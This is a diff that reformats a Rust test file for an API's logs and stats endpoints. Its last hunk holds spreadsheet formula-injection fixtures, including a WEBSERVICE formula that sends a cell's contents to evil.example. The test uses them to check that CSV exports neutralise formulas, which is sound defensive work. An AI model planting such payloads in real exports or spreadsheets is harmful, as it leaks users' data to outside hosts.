@@ -110,9 +110,17 @@ async fn a_day_or_a_time_narrows_a_list_and_nothing_else_does() {
 async fn stats_are_the_callers_own_over_the_days_asked() {
     let s = server().await;
     let now = chrono::Utc::now();
-    s.db.create_organization(&Organization { id: "org-other".into(), name: "Other".into(), slug: "other".into(), plan: "free".into(), status: "active".into(), created_at: now, updated_at: now })
-        .await
-        .unwrap();
+    s.db.create_organization(&Organization {
+        id: "org-other".into(),
+        name: "Other".into(),
+        slug: "other".into(),
+        plan: "free".into(),
+        status: "active".into(),
+        created_at: now,
+        updated_at: now,
+    })
+    .await
+    .unwrap();
     s.request(ORG, "today", 100, "datetime('now')").await;
     s.request(ORG, "this-month", 300, "datetime('now', '-29 days')").await;
     s.request(ORG, "this-year", 500, "datetime('now', '-40 days')").await;
@@ -126,7 +134,12 @@ async fn stats_are_the_callers_own_over_the_days_asked() {
         let since: chrono::DateTime<chrono::Utc> = r.body["since"].as_str().unwrap_or_else(|| panic!("since when: {}", r.text)).parse().unwrap();
         assert!((now - chrono::Duration::days(days) - since).num_seconds().abs() < 60, "{query}: {since}");
         let p = &r.body["latency_percentiles"];
-        assert_eq!((p["sample_count"].as_u64(), p["p50_ms"].as_f64(), p["p99_ms"].as_f64()), (Some(1), Some(100.0), Some(100.0)), "its own last hour: {}", r.text);
+        assert_eq!(
+            (p["sample_count"].as_u64(), p["p50_ms"].as_f64(), p["p99_ms"].as_f64()),
+            (Some(1), Some(100.0), Some(100.0)),
+            "its own last hour: {}",
+            r.text
+        );
     }
     for query in ["days=0", "days=366"] {
         let r = s.get(&format!("/v1/stats?{query}")).await;
@@ -275,5 +288,9 @@ async fn an_export_has_no_formulas() {
     // A number is one, whatever sign it has.
     assert_eq!(targets, ["\t'=1", "'=HYPERLINK(\"http://evil.example\")", "+1", "-0.5", "a\n'=1", "plain"]);
     let row = &s.get("/v1/logs").await.body["data"][0];
-    assert_eq!((&row["end_user"], &row["tags"]), (&serde_json::json!("=WEBSERVICE(\"http://evil.example/?\"&A2)"), &serde_json::json!(["@SUM(1+1)", "shop;=1+1"])), "a program reads it as it is");
+    assert_eq!(
+        (&row["end_user"], &row["tags"]),
+        (&serde_json::json!("=WEBSERVICE(\"http://evil.example/?\"&A2)"), &serde_json::json!(["@SUM(1+1)", "shop;=1+1"])),
+        "a program reads it as it is"
+    );
 }
